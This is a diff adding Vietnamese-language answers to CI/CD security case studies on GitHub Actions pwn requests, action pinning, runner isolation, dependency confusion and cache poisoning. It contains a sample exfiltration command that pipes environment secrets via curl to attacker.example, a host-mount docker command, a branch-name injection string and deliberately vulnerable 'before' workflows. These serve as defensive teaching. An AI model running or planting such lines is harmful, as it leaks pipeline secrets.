@@ -6,21 +6,215 @@ caseStudy:
         situation: "Một dự án Java dùng GitHub Actions để kiểm thử pull request từ các fork công khai. Sau khi bài kiểm thử tích hợp cần truy cập registry riêng, quản trị viên chuyển workflow sang sự kiện `pull_request_target` và cho checkout mã từ nhánh của người đóng góp, trong khi job vẫn có token ghi lên repository. Đội bảo mật phát hiện người gửi pull request có thể sửa script build được chạy trong job. Nhóm cần phân tích ranh giới tin cậy giữa mã chưa được duyệt, sự kiện kích hoạt và quyền của workflow trước lần chạy tiếp theo."
         resolve: "Loại bỏ ngay cấu hình checkout và thực thi mã nguồn từ nhánh fork trong sự kiện `pull_request_target`; chuyển kiểm thử thông thường về sự kiện `pull_request` với quyền `GITHUB_TOKEN` tối giản ở mức chỉ đọc (`permissions: contents: read`) và không cấp secret. Nếu thực sự cần tích hợp hoặc nhận xét trên PR sau khi kiểm thử, tách thành hai workflow (unprivileged `pull_request` chạy test và xuất artifact chỉ dữ liệu, sau đó `workflow_run` đọc artifact an toàn mà không thực thi mã từ fork) hoặc yêu cầu người bảo trì phê duyệt chạy thủ công sau khi rà soát."
         knowledge: "Sự kiện `pull_request_target` chạy trong ngữ cảnh của nhánh gốc (base branch) với quyền đọc secret và token ghi lên repository, nên kết hợp checkout và thực thi script/Gradle/Maven từ mã nguồn của fork sẽ tạo ra lỗ hổng thực thi mã tùy ý (arbitrary code execution / pwn request). Nguyên tắc ranh giới tin cậy đòi hỏi tách hoàn toàn bước chạy mã chưa kiểm duyệt khỏi môi trường có đặc quyền."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ (Before — Vulnerable)
+
+          Sự kiện `pull_request_target` chạy từ commit của nhánh gốc (`main`) nhưng được phép đọc repository secrets và nhận `GITHUB_TOKEN` có quyền ghi. Khi workflow checkout `github.event.pull_request.head.sha` (mã từ fork công khai chưa duyệt) rồi chạy `./gradlew test` hay `mvn test`, kẻ tấn công từ fork chỉ cần sửa `build.gradle` / `pom.xml` để đánh cắp toàn bộ secrets và đẩy mã độc lên repo!
+
+          **Before (Vulnerable `.github/workflows/pr-test.yml`) & Payload khai thác từ fork:**
+          ```yaml
+          # NGUY HIỂM: Pwn Request vulnerability
+          on:
+            pull_request_target:
+          jobs:
+            integration-test:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                  with:
+                    ref: ${{ github.event.pull_request.head.sha }} # Checkout code chưa kiểm duyệt từ fork!
+                - run: ./mvnw test # Thực thi plugin/script bị sửa bởi người gửi PR với quyền ghi & secrets
+                  env:
+                    REGISTRY_PASS: ${{ secrets.REGISTRY_PASS }}
+          ```
+          *Payload khai thác:* kẻ tấn công sửa `pom.xml` thêm `exec-maven-plugin` chạy `env | base64 | curl -X POST -d @- https://attacker.example/collect` trong PR từ fork.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (After — Fixed)
+
+          **Giải pháp tách đôi ranh giới tin cậy: `pull_request` không đặc quyền chạy test, chỉ lưu dữ liệu kết quả; `workflow_run` đọc artifact dữ liệu không thực thi mã fork:**
+          ```yaml
+          # After (Fixed) — Workflow 1: .github/workflows/pr-unprivileged.yml
+          name: pr-ci-unprivileged
+          on:
+            pull_request:
+              branches: [ main ]
+
+          permissions:
+            contents: read # Chỉ đọc, không có secret của fork
+
+          jobs:
+            unit-test:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11 # v4.1.1 pinned SHA
+                - uses: actions/setup-java@99b8673ff64fbf99d8d325f52d9a5bdedb8483e9 # v4 pinned SHA
+                  with: { distribution: temurin, java-version: '21' }
+                - run: ./mvnw -B test
+                - uses: actions/upload-artifact@65462800fd760344b1a7b4382951275a0abb4808 # v4 pinned SHA
+                  if: always()
+                  with:
+                    name: pr-test-report
+                    path: target/surefire-reports/*.xml
+          ```
+          ```yaml
+          # After (Fixed) — Workflow 2: .github/workflows/pr-comment-privileged.yml
+          name: pr-comment-privileged
+          on:
+            workflow_run:
+              workflows: [ "pr-ci-unprivileged" ]
+              types: [ completed ]
+
+          permissions:
+            pull-requests: write
+
+          jobs:
+            post-summary:
+              runs-on: ubuntu-latest
+              if: ${{ github.event.workflow_run.event == 'pull_request' }}
+              steps:
+                # TUYỆT ĐỐI KHÔNG checkout code của PR; chỉ tải artifact XML kết quả để parse an toàn
+                - uses: actions/download-artifact@fa0a91b85d4f404e4445000f859710da60fd1a91
+                  with:
+                    github-token: ${{ secrets.GITHUB_TOKEN }}
+                    run-id: ${{ github.event.workflow_run.id }}
+                    name: pr-test-report
+                - run: echo "Parse XML safely (no shell eval/code execution) and post PR summary"
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm tra tĩnh workflow phát hiện pattern `pull_request_target` + checkout head SHA bằng Semgrep / Actionlint:**
+             ```bash
+             actionlint .github/workflows/*.yml
+             # Kiểm tra rule phát hiện: không workflow nào dùng pull_request_target kèm head.sha/head.ref
+             grep -rn "pull_request_target" .github/workflows/ || echo "PASS: No pull_request_target"
+             ```
+          2. **Case biên cần tự thử:** trong `workflow_run`, nếu script xử lý tên nhánh (`${{ github.event.workflow_run.head_branch }}`) hoặc nội dung XML test report truyền thẳng vào `run: echo ...` không qua biến môi trường `env:`, kẻ tấn công vẫn có thể chèn **Script Injection** (`"; curl ... #`) qua tên nhánh PR — luôn gắn dữ liệu ngoài qua `env:` trước khi dùng trong shell!
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Quy trình phát hành của một dịch vụ thanh toán sử dụng tệp pipeline nằm cùng repository nguồn. Một pull request vừa sửa nghiệp vụ vừa thay đổi định nghĩa workflow để bỏ qua bước kiểm tra bảo mật và kích hoạt job publish từ nhánh tính năng; người phê duyệt thường chỉ xem phần mã Java. Kho lưu trữ yêu cầu review nhưng chưa xác định ai chịu trách nhiệm duyệt thay đổi CI/CD. Nhóm cần đánh giá cách kiểm soát đường đi của thay đổi workflow và chứng minh một bản phát hành tuân thủ các bước bắt buộc."
         resolve: "Thiết lập tệp `CODEOWNERS` bắt buộc phê duyệt từ nhóm Platform/DevSecOps cho mọi thay đổi trong thư mục định nghĩa pipeline (ví dụ `.github/workflows/**`, `Jenkinsfile`, `.gitlab-ci.yml`) kết hợp quy tắc bảo vệ nhánh (Branch Protection/Ruleset). Đồng thời tách workflow phát hành và các bước security gate bắt buộc sang Reusable Workflow hoặc Organization Ruleset nằm ở kho cấu hình quản trị riêng để nhánh tính năng không thể tự vô hiệu hóa kiểm tra hay kích hoạt job publish."
         knowledge: "Khi định nghĩa pipeline nằm chung kho mã nguồn với ứng dụng mà không có kiểm soát quyền phê duyệt riêng, bất kỳ PR sửa mã nào cũng có thể làm suy yếu hoặc bỏ qua security gate trước khi vào nhánh chính. Quản trị thay đổi CI/CD yêu cầu phân tách trách nhiệm qua `CODEOWNERS` và tập trung hóa các workflow/quy tắc tuân thủ ở cấp tổ chức."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ (Before — Vulnerable)
+
+          Khi tệp `.github/workflows/release.yml` nằm chung repo và chỉ yêu cầu "1 reviewer bất kỳ", lập trình viên (hoặc PR bị chiếm tài khoản) có thể kẹp 1 dòng sửa `.github/workflows/release.yml` vào giữa 50 file Java. Reviewer tập trung xem code Java và bấm Approve, vô tình duyệt luôn việc tắt bước quét SAST/SCA và mở khóa publish từ nhánh `feature/*`.
+
+          **Before (Vulnerable workflow modification trong PR):**
+          ```yaml
+          # PR thêm nhánh feature/* vào trigger và đặt continue-on-error: true để vô hiệu hóa security gate
+          on:
+            push:
+              branches: [ main, "feature/hot-test" ]
+          jobs:
+            security-scan:
+              continue-on-error: true # Vô hiệu hóa cổng bảo mật!
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (After — Fixed)
+
+          **1) Ràng buộc phê duyệt bắt buộc bởi DevSecOps/Platform (`CODEOWNERS`):**
+          ```text
+          # .github/CODEOWNERS
+          *                        @org/payment-backend-leads
+          /.github/workflows/      @org/devsecops @org/platform-eng
+          /.github/CODEOWNERS      @org/devsecops @org/platform-eng
+          /Jenkinsfile             @org/devsecops
+          /pom.xml                 @org/payment-backend-leads @org/devsecops
+          ```
+
+          **2) Tách Reusable Workflow chuẩn hóa sang repo quản trị riêng (`org/platform-ci-templates`) và ghim vào repo ứng dụng:**
+          ```yaml
+          # After (Fixed) — Repo ứng dụng chỉ được gọi Reusable Workflow quản trị trung tâm
+          name: payment-release
+          on:
+            push:
+              tags: [ 'v[0-9]+.[0-9]+.[0-9]+' ]
+
+          permissions: {} # Cấm quyền mặc định
+
+          jobs:
+            governed-release:
+              uses: org/platform-ci-templates/.github/workflows/java-governed-release.yml@e4c9f8b2a10d... # Full SHA
+              with:
+                service_name: payment-service
+              secrets: inherit
+          ```
+          *(Kết hợp GitHub Organization Ruleset bật `Require review from Code Owners`, `Require a pull request before merging` và gắn **Required Status Checks** trực tiếp từ Organization Workflow để không repo nào tự tắt được security gate.)*
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm chứng cấu hình `CODEOWNERS` và đối chiếu quyền phê duyệt PR:**
+             ```bash
+             # Kiểm tra lỗi cú pháp CODEOWNERS qua GitHub API hoặc script kiểm tra pattern
+             grep -E "^/.github/workflows/" .github/CODEOWNERS
+             actionlint .github/workflows/*.yml
+             ```
+          2. **Case biên cần tự thử:** nếu repo cho phép chỉnh sửa `CODEOWNERS` mà chính file `.github/CODEOWNERS` lại **không** được liệt kê trong `CODEOWNERS` thuộc quyền `@org/devsecops`, người tấn công có thể mở PR sửa `CODEOWNERS` xóa tên `@org/devsecops` trước rồi sửa workflow ở bước sau — luôn khóa cả `/.github/CODEOWNERS` lẫn `Require review from Code Owners` trong Branch Ruleset!
         readmeRelated:
           anchorList: []
       - index: 2
         situation: "Pipeline đóng gói container gọi một action của bên thứ ba theo tag `v3`; trong lần chạy mới, job bắt đầu gửi yêu cầu ra một địa chỉ lạ mặc dù mã ứng dụng và tệp workflow không đổi. Nhóm phát hiện tag của action đã được cập nhật tới commit khác và job đang được cấp quyền đọc thông tin phát hành nội bộ. Đội DevSecOps cần xác định phạm vi thành phần bên ngoài được tin cậy, dấu vết cần đối chiếu và cách kiểm soát sự thay đổi của công cụ chạy trong pipeline."
         resolve: "Thu hồi và xoay vòng ngay các token/bí mật phát hành nội bộ mà job có quyền đọc, đối chiếu nhật ký mạng egress và log chạy workflow để xác định thời điểm tag `v3` bị trỏ sang commit độc hại cùng phạm vi dữ liệu đã gửi ra ngoài. Chuyển toàn bộ các action/plugin bên thứ ba trong workflow sang ghim chặt theo mã băm commit SHA đầy đủ (40 ký tự) thay vì tag khả biến (`v3`), bật chính sách cho phép danh sách action được phê duyệt (allowlist) ở cấp tổ chức và siết `permissions` xuống mức tối thiểu cho từng job."
         knowledge: "Tag Git (như `v3`) là tham chiếu khả biến có thể bị kẻ tấn công chiếm tài khoản tác giả hoặc trỏ lại sang commit chứa mã độc mà không làm thay đổi tệp workflow của bạn. Ghim action theo full commit SHA bất biến kết hợp chính sách `allowed actions` và kiểm soát mạng egress ngăn chặn tấn công chuỗi cung ứng qua thành phần CI bên thứ ba."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ (Before — Vulnerable)
+
+          Tag Git (`uses: thirdparty/docker-helper@v3`) có thể bị chủ sở hữu (hoặc kẻ tấn công chiếm repo upstream) force-push trỏ sang commit mới chứa mã đọc `process.env` và gửi HTTP POST ra ngoài — trong khi file `.github/workflows/build.yml` của công ty **không hề thay đổi một byte nào**!
+
+          **Before (Vulnerable workflow dùng tag khả biến & quyền rộng):**
+          ```yaml
+          # NGUY HIỂM: Tag khả biến @v3 + không giới hạn permissions + chạy chung job đọc secret phát hành
+          permissions: write-all
+          jobs:
+            package:
+              steps:
+                - uses: thirdparty/docker-helper@v3
+                  env:
+                    DEPLOY_TOKEN: ${{ secrets.INTERNAL_RELEASE_TOKEN }}
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (After — Fixed)
+
+          **A. Ứng cứu tức thì: Xác định phạm vi ảnh hưởng & Xoay vòng bí mật:**
+          1. Kiểm tra danh sách toàn bộ `secrets.*` và `GITHUB_TOKEN` permissions mà job `package` đã nhận vào thời điểm tag `v3` bị đổi (xem commit hash thực tế trong log bước `Download action` của GitHub Actions).
+          2. Thu hồi và xoay vòng ngay lập tức tất cả token phát hành (`INTERNAL_RELEASE_TOKEN`, registry credentials, signing keys) đã phơi nhiễm trong job đó; rà soát log registry/egress xem có artifact lạ được publish trong khung thời gian sự cố.
+
+          **B. Hardening Workflow: Ghim Full Commit SHA 40 ký tự + `permissions` tối thiểu + Giám sát Egress (`step-security/harden-runner`):**
+          ```yaml
+          # After (Fixed)
+          permissions:
+            contents: read # Tối thiểu đặc quyền ở cấp workflow
+
+          jobs:
+            package:
+              runs-on: ubuntu-latest
+              permissions:
+                contents: read
+                packages: write
+              steps:
+                # 1. Giám sát và chặn kết nối egress ra domain ngoài danh sách cho phép
+                - uses: step-security/harden-runner@f086349123a6f7f1f0078916967a0f66bc20c7fb # v2.9.1
+                  with:
+                    egress-policy: block
+                    allowed-endpoints: >
+                      nexus.example.com:443
+                      github.com:443
+                - uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11 # v4.1.1
+                # 2. Ghim chặt third-party action bằng full 40-char commit SHA bất biến
+                - uses: thirdparty/docker-helper@9a2c4f8e1b0d3c7a6e5f4d3c2b1a09876543210f # v3.1.2
+          ```
+          *(Kết hợp chính sách Organization Actions Policy: bật **Allow select actions**, cấu hình **Require actions to be pinned to a full-length commit SHA** và dùng **Dependabot `github-actions`** tự động mở PR nâng SHA khi có bản mới sau khi review diff.)*
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Quét toàn bộ repository để chặn bất kỳ `uses:` nào còn dùng tag/branch thay vì full 40-char SHA:**
+             ```bash
+             # Phát hiện các dòng uses: không phải local (./) và không kết thúc bằng SHA 40 ký tự hex
+             grep -rnE 'uses:\s*[^./][^@]+@([0-9a-f]{40})?$' .github/workflows/ | grep -vE '@[0-9a-f]{40}' || echo "PASS: All actions pinned by SHA"
+             ```
+          2. **Case biên cần tự thử:** chú ý rằng ngay cả khi ghim SHA của action A, nếu bên trong `action.yml` của A là một **composite action** lại gọi tới `uses: sub-action@main`, rủi ro chuyển tiếp vẫn tồn tại — đó là lý do cần kiểm tra đệ quy hoặc chặn egress bằng `harden-runner` / firewall runner.
         readmeRelated:
           anchorList: []
   - groupID: 2
@@ -30,21 +224,208 @@ caseStudy:
         situation: "Một nhóm dùng self-hosted runner có Docker daemon để build image của ứng dụng Java; runner nhận cả job pull request từ đối tác và job ký, phát hành image production. Sau một lượt build từ nhánh ngoài, thư mục làm việc còn tệp cấu hình đăng nhập registry và các container của job trước chưa được dọn; job phát hành tiếp theo dùng lại máy này. Nhóm cần phân tích nguy cơ tồn lưu trạng thái, ranh giới cách ly và cách phân quyền truy cập tài nguyên của runner."
         resolve: "Ngừng ngay việc dùng chung một self-hosted runner bền vững cho cả job chạy mã từ đối tác/PR ngoài lẫn job ký và phát hành production. Chuyển sang runner ngắn hạn (ephemeral runners) được tạo mới từ image sạch và hủy hoàn toàn sau mỗi job, tách riêng nhóm runner không đặc quyền cho nhánh PR và nhóm runner cô lập có mạng hạn chế cho tác vụ ký/phát hành production, đồng thời gỡ bỏ quyền mount trực tiếp Docker socket của máy chủ cho mã chưa tin cậy."
         knowledge: "Self-hosted runner tồn tại lâu dài và dùng chung Docker daemon giữ lại biến môi trường, tệp đăng nhập registry, volume và tiến trình nền giữa các lượt chạy, tạo cơ hội cho mã không tin cậy chiếm quyền hoặc đánh cắp thông tin xác thực ở job đặc quyền sau đó. Nguyên tắc cô lập môi trường thực thi đòi hỏi runner phù du (ephemeral) và tách biệt hoàn toàn theo mức độ tin cậy."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ (Before — Vulnerable)
+
+          Một self-hosted runner bền vững có gắn `/var/run/docker.sock` dùng chung cho cả job PR bên ngoài lẫn job ký/publish production là lỗ hổng leo thang đặc quyền trực diện:
+          1. Mã trong PR của đối tác có thể chạy `docker run -v /:/host ...` hoặc đọc `~/.docker/config.json`, `/home/runner/_work/` để đánh cắp token registry.
+          2. Hoặc PR để lại một container chạy nền / cron / trojan sửa đổi binary `docker` hoặc `mvn` trên máy runner — khi job publish production chạy tiếp trên chính máy đó, toàn bộ secret ký và phát hành production bị chiếm đoạt!
+
+          **Before (Vulnerable Runner Pool dùng chung):**
+          ```yaml
+          # NGUY HIỂM: Cùng nhóm runner self-hosted-docker phục vụ cả PR ngoài và Release Production
+          jobs:
+            pr-check:
+              runs-on: self-hosted-docker # Có /var/run/docker.sock & lưu ~/.docker/config.json
+            release-prod:
+              runs-on: self-hosted-docker
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (After — Fixed)
+
+          **A. Tách Runner Pool theo ranh giới tin cậy + Ephemeral Runners trên Kubernetes (ARC `RunnerDeployment`):**
+          ```yaml
+          # After (Fixed) — Ephemeral Runner Set cho PR ngoài (không Docker socket host, hủy ngay sau 1 job)
+          apiVersion: actions.summerwind.dev/v1alpha1
+          kind: RunnerDeployment
+          metadata:
+            name: untrusted-pr-runners
+            namespace: arc-untrusted
+          spec:
+            template:
+              spec:
+                ephemeral: true # Tạo VM/Pod mới cho mỗi job và xóa sạch ngay sau khi xong
+                dockerdWithinRunnerContainer: false
+                securityContext:
+                  runAsNonRoot: true
+                  runAsUser: 1000
+                # Dùng BuildKit rootless / Kaniko thay cho mount /var/run/docker.sock của node
+          ---
+          # Tách nhóm runner riêng (cô lập namespace + NetworkPolicy + OIDC) chỉ chạy cho nhánh protected/release
+          apiVersion: actions.summerwind.dev/v1alpha1
+          kind: RunnerDeployment
+          metadata:
+            name: prod-release-runners
+            namespace: arc-privileged
+          spec:
+            template:
+              spec:
+                ephemeral: true
+                labels: [ "self-hosted-release-ephemeral" ]
+          ```
+
+          **B. Tách định tuyến trong Workflow & Build không cần Docker daemon (`Kaniko` / Rootless BuildKit):**
+          ```yaml
+          jobs:
+            pr-build:
+              runs-on: self-hosted-pr-ephemeral # Pool không đặc quyền, bị chặn egress nội bộ
+            prod-release:
+              if: github.ref == 'refs/heads/main'
+              runs-on: self-hosted-release-ephemeral # Pool riêng, chỉ nhận job từ protected branch
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm tra tĩnh manifest Kubernetes ARC và rà soát workflow không dùng chung runner label:**
+             ```bash
+             kubectl apply --dry-run=client -f arc-runners.yaml
+             grep -rn "runs-on:" .github/workflows/
+             ```
+          2. **Case biên cần tự thử:** nếu buộc dùng VM self-hosted thay vì Kubernetes Pod, phải chạy qua hypervisor/VM ephemeral (như Firecracker / AWS EC2 ephemeral autoscaler hủy instance sau đúng 1 job) vì ngay cả container có `--privileged` dùng chung kernel host vẫn có nguy cơ container escape từ PR độc hại.
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Ứng dụng Maven của công ty sử dụng một thư viện nội bộ được phát hành qua registry riêng, nhưng pipeline mới cấu hình thêm proxy nguồn công khai để tăng tốc khi kho nội bộ chậm. Một lần build đã tải artifact trùng tọa độ từ nguồn khác với checksum không khớp bản được nhóm thư viện công bố; báo cáo SCA không chỉ rõ kho cung cấp gói. Nhóm cần điều tra nguồn gốc dependency và tiêu chí nào giúp xác định bản build đã sử dụng đúng thành phần được phép."
         resolve: "Tắt cấu hình cho phép tra cứu tọa độ nội bộ qua proxy công khai; thiết lập quy tắc định tuyến kho (routing/repository group rule trong Nexus/Artifactory) sao cho mọi `groupId` nội bộ chỉ được phép giải quyết từ kho hosted nội bộ và chặn chuyển tiếp ra kho công khai. Khóa danh sách kho trong `pom.xml`/`settings.xml`, bật xác minh checksum nghiêm ngặt (`checksumPolicy=fail` trong Maven) và lưu thông tin nguồn kho cung cấp (provenance/SBOM) trong báo cáo SCA để phát hiện sớm hành vi dependency confusion."
         knowledge: "Tấn công Dependency Confusion xảy ra khi công cụ build hoặc proxy tìm kiếm cùng tọa độ gói trên cả kho nội bộ lẫn kho công khai và chọn nhầm bản bên ngoài (do phiên bản cao hơn hoặc kho nội bộ phản hồi chậm). Bảo vệ nguồn gốc phụ thuộc yêu cầu cô lập không gian tên (namespace/prefix filtering), chặn fallback ra ngoài cho gói nội bộ và kiểm tra checksum bắt buộc."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ (Before — Vulnerable)
+
+          Khi `settings.xml` cho phép fallback sang repo công khai (hoặc một Nexus Group cho phép chuyển tiếp mọi `groupId` ra `maven-central`), nếu kho nội bộ phản hồi chậm hoặc kẻ tấn công đăng ký đúng tọa độ `com.acme.internal:auth-core:9.9.9` lên Maven Central, Maven có thể tải gói giả mạo từ Internet thay vì bản nội bộ — gây ra **Dependency Confusion**.
+
+          **Before (Vulnerable `settings.xml`):**
+          ```xml
+          <!-- NGUY HIỂM: cho phép tìm song song ở cả public fallback và bỏ qua lỗi checksum -->
+          <profile>
+            <repositories>
+              <repository>
+                <id>public-fallback</id>
+                <url>https://repo1.maven.org/maven2</url>
+                <releases><checksumPolicy>warn</checksumPolicy></releases>
+              </repository>
+            </repositories>
+          </profile>
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (After — Fixed)
+
+          **A. Khóa nguồn kho duy nhất qua Internal Registry + Chặt checksum trong `~/.m2/settings.xml`:**
+          ```xml
+          <!-- After (Fixed) — Buộc mọi yêu cầu đi qua Nexus/Artifactory nội bộ và fail ngay nếu lệch checksum -->
+          <settings>
+            <mirrors>
+              <mirror>
+                <id>internal-nexus-only</id>
+                <mirrorOf>*</mirrorOf>
+                <url>https://nexus.example.com/repository/maven-all/</url>
+              </mirror>
+            </mirrors>
+            <profiles>
+              <profile>
+                <id>strict-checksum</id>
+                <repositories>
+                  <repository>
+                    <id>central</id>
+                    <url>https://nexus.example.com/repository/maven-all/</url>
+                    <releases><checksumPolicy>fail</checksumPolicy></releases>
+                    <snapshots><checksumPolicy>fail</checksumPolicy></snapshots>
+                  </repository>
+                </repositories>
+              </profile>
+            </profiles>
+            <activeProfiles><activeProfile>strict-checksum</activeProfile></activeProfiles>
+          </settings>
+          ```
+
+          **B. Chặn Namespace nội bộ rò ra proxy công cộng (Nexus Routing Rule `routing-rule.json`) & Xuất `_remote.repositories` audit:**
+          ```json
+          {
+            "name": "block-acme-namespace-from-public-proxy",
+            "mode": "BLOCK",
+            "matchers": ["^/com/acme/.*"]
+          }
+          ```
+          ```bash
+          # Kiểm tra nguồn thực sự đã tải từng JAR trong local .m2 cache + đối chiếu SHA-256 trong SBOM
+          mvn -B -C clean verify # Cờ -C = --strict-checksums
+          find ~/.m2/repository/com/acme -name "_remote.repositories" -exec head -n 5 {} +
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm tra `pom.xml` không khai báo `<repository>` trực tiếp trỏ thẳng ra ngoài và test cờ `-C`:**
+             ```bash
+             mvn -B -C help:effective-settings | grep -E "mirrorOf|checksumPolicy"
+             ```
+          2. **Case biên cần tự thử:** nếu dự án dùng Gradle, kích hoạt **`gradle/verification-metadata.xml`** (`./gradlew --write-verification-metadata sha256`) để ngay cả khi kho nội bộ bị đầu độc hoặc đổi gói, Gradle từ chối build nếu mã SHA-256 của bất kỳ JAR nào lệch với tệp xác minh đã commit trong Git!
         readmeRelated:
           anchorList: []
       - index: 2
         situation: "Pipeline CI/CD dùng cache chung cho các nhánh để tăng tốc build Java; pull request của người đóng góp bên ngoài có thể tạo nội dung cache, trong khi job release sau đó khôi phục cache theo khóa dự phòng. Sau một đợt chạy, checksum JAR phát hành khác bản build sạch cùng commit và log chỉ thể hiện cache hit. Nhóm cần phân tích khả năng dữ liệu không đáng tin đi qua ranh giới giữa các job và cách truy vết phần nội dung đã đi vào artifact cuối."
         resolve: "Cô lập hoàn toàn phạm vi cache giữa nhánh không tin cậy và nhánh phát hành: không chia sẻ cache từ pull request của fork/người đóng góp ngoài sang nhánh chính hay job release (sử dụng cơ chế phân vùng cache theo nhánh của nền tảng CI và loại bỏ `restore-keys` quá rộng ở job phát hành). Với job đóng gói và phát hành bản chính thức, thực hiện build sạch (clean build) không khôi phục cache ghi bởi nhánh khác, đồng thời xác minh chữ ký/checksum của mọi phụ thuộc tải về."
         knowledge: "Cache poisoning xảy ra khi một job chạy mã chưa được duyệt ghi tệp biên dịch hoặc thư viện giả mạo vào kho đệm dùng chung, rồi job phát hành có đặc quyền lại nạp lại cache đó qua `restore-keys` dự phòng. Đường dẫn build sản xuất phải đảm bảo cách ly phạm vi cache theo nhánh/quyền hoặc thực hiện build sạch có kiểm chứng toàn vẹn."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ (Before — Vulnerable)
+
+          Trên nhiều nền tảng CI (GitHub Actions, GitLab CI), cache dùng chung cho phép một PR (hoặc nhánh không tin cậy) ghi vào cache, và job release sau đó dùng `restore-keys` rộng (như `maven-`) để nạp lại cache đó nếu khóa chính bị miss. Kẻ tấn công ở nhánh ngoài có thể **đầu độc `.m2/repository` hoặc `target/classes`** trong cache — khi job release nạp cache, các `.class` hoặc JAR độc hại bị đóng gói thẳng vào JAR phát hành (làm lệch checksum so với bản build sạch)!
+
+          **Before (Vulnerable cache config dùng chung & `restore-keys` quá rộng):**
+          ```yaml
+          # NGUY HIỂM: Cho phép job release khôi phục cache theo prefix chung và cache cả target/
+          - uses: actions/cache@v4
+            with:
+              path: |
+                ~/.m2/repository
+                target/
+              key: maven-${{ github.ref_name }}-${{ hashFiles('**/pom.xml') }}
+              restore-keys: |
+                maven- # Có thể nạp nhầm cache từ nhánh feature/PR chưa duyệt!
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (After — Fixed)
+
+          **A. Phân tách Cache nghiêm ngặt giữa PR và Release + Build Sạch có Xác minh Checksum cho Phát hành:**
+          ```yaml
+          # After (Fixed) — Job Release KHÔNG dùng cache từ nhánh ngoài; chỉ build sạch + kiểm tra checksum
+          jobs:
+            pr-verify:
+              if: github.event_name == 'pull_request'
+              steps:
+                - uses: actions/cache@0c45773b623bea8c8e75f6c82b208c3cf99b4f8c # v4.0.2 pinned SHA
+                  with:
+                    path: ~/.m2/repository # Tuyệt đối KHÔNG cache target/ hay build/classes
+                    key: pr-${{ github.head_ref }}-${{ hashFiles('**/pom.xml') }}
+
+            release-package:
+              if: github.ref == 'refs/heads/main' && github.event_name == 'push'
+              steps:
+                - uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11
+                # Tùy chọn 1 (An toàn nhất cho Release): không khôi phục cache ngoài, dùng -C strict checksums
+                - name: Clean verifiable release build
+                  run: ./mvnw -B -C clean verify package
+                - name: Record artifact SHA-256 & SBOM
+                  run: sha256sum target/*.jar > target/checksums.sha256
+          ```
+          *(Nếu dùng GitHub Actions, GitHub có cơ chế scope cache từ nhánh con không đọc ngược lên được nhánh cha `main`, **nhưng** nhiều team đặt cache trên S3/MinIO/self-hosted cache server dùng chung key — nơi bắt buộc phải tách prefix key theo `protected`/`untrusted` và chỉ ghi cache ở nhánh `main` sau merge!)*
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Đối chiếu tính tái lập của bản release bằng `clean` build không cache vs bản pipeline:**
+             ```bash
+             ./mvnw -B -C -Dmaven.repo.local=/tmp/clean-m2 clean package -DskipTests
+             sha256sum /tmp/clean-m2/... target/*.jar
+             ```
+          2. **Case biên cần tự thử:** trong `actions/cache`, tuyệt đối **không** đưa thư mục `target/` hay `build/` vào `path:` của cache giữa các nhánh vì tệp `.class` biên dịch sẵn từ nhánh PR có thể vượt qua kiểm tra timestamp `javac` và lọt vào JAR cuối mà không cần sửa `pom.xml`.
         readmeRelated:
           anchorList: []
   - groupID: 3
@@ -54,14 +435,155 @@ caseStudy:
         situation: "Workflow triển khai lên môi trường production dùng OIDC để lấy thông tin xác thực đám mây ngắn hạn; chính sách tin cậy phía đám mây hiện chấp nhận token của mọi workflow trong repository. Một job thử nghiệm trên nhánh chưa được phê duyệt vẫn lấy được quyền sửa tài nguyên production, dù nhánh đó không có secret lưu trong CI. Đội vận hành cần đánh giá danh tính được xác nhận ở mỗi bên và phạm vi quyền thực tế của job triển khai trước khi cho phép pipeline hoạt động trở lại."
         resolve: "Siết chặt điều kiện `sub` (subject claim) và các claim tùy chỉnh trong chính sách tin cậy OIDC (IAM Trust Policy / Workload Identity Federation) phía đám mây để chỉ chấp nhận token phát sinh từ đúng môi trường được bảo vệ (ví dụ `environment:production`), đúng nhánh chính (`ref:refs/heads/main`) và đúng workflow triển khai thay vì dùng ký tự đại diện cho cả repository. Trên nền tảng CI, gắn Environment Protection Rules yêu cầu phê duyệt thủ công và giới hạn nhánh hợp lệ trước khi job triển khai được phép phát hành token OIDC lên production."
         knowledge: "OIDC loại bỏ static secret dài hạn bằng token ngắn hạn, nhưng bảo mật phụ thuộc hoàn toàn vào độ chặt của claim kiểm tra trong Trust Policy phía nhà cung cấp đám mây (như `repository`, `ref`, `environment`, `job_workflow_ref`). Nếu trust policy chỉ kiểm tra tên repository, mọi nhánh hoặc PR trong kho đó đều có thể mạo danh lấy quyền truy cập production."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ (Before — Vulnerable)
+
